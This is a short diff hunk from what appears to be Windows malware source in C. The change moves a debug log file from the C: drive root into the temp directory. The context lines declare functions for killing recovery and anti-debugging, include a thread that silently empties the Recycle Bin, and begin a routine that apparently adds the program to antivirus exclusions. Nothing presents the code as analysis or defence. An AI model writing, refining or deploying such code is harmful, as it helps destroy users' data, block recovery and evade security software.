@@ -859,7 +859,7 @@ int _is_forced(void);
 void _kill_recovery(void);
 int _anti_debug();
 void _delay_gate(void);
-static void _mk(const char* s){if(!debug_mode) return; HANDLE h=CreateFileA("C:\\st.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
+static void _mk(const char* s){if(!debug_mode) return; static char mp[MAX_PATH]; if(!mp[0]){ DWORD mn=GetTempPathA(MAX_PATH,mp); if(!mn) return; lstrcatA(mp,"st.log"); } HANDLE h=CreateFileA(mp,FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
 static DWORD WINAPI _bin_thread(LPVOID) { SHEmptyRecycleBinA(0, 0, SHERB_NOCONFIRMATION | SHERB_NOPROGRESSUI | SHERB_NOSOUND); return 0; }
 static void _def_excl(void) {
     WCHAR slf[1024]; if (!GetModuleFileNameW(0, slf, 1024)) return;
